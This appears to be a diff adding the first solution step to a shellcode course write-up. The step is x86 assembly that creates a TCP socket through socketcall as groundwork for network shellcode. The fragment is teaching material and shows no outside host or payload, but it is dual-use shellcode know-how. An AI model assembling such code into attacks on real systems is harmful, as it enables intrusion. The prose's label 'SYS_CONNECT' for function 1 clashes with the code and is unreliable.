@@ -17,6 +17,32 @@ The analyzing of the shell_bind_tcp shellcode in the couse shows the general arc
 
 ## Solution
 
+As first part, we have to create the tcp socket using socketcall (syscall 102). The man page shows us the syntax:
+
+
+ and socket function=1 for SYS_CONNECT with the following parameters:
+* protocol=0 for IPPROTO_IP
+* type=1 for SOCK_STREAM
+* domain=2 for AF_INET
+
+```asm
+	;SOCKETCALL (for SOCKET)
+	xor eax,eax
+	mov al, 102 	;syscall=102 for socketcall
+	xor ebx,ebx
+	mov bl, 1	;socket function=1 for SYS_SOCKET
+
+	;SYS_SOCKET arguments (in reverse order for stack)
+	;int socket(int domain, int type, int protocol);
+	xor edx,edx
+	push edx	;protocol=0 for IPPROTO_IP
+	push ebx	;type=1 for SOCK_STREAM
+	push byte 0x02	;domain=2 for AF_INET
+	mov ecx,esp	;Pointer to arguments on stack in ecx
+	int 0x80	;Run syscall 102
+	
+	mov esi, eax	;save socket file descriptor
+```
 ## Test
 The Shellcode works as expected:
 
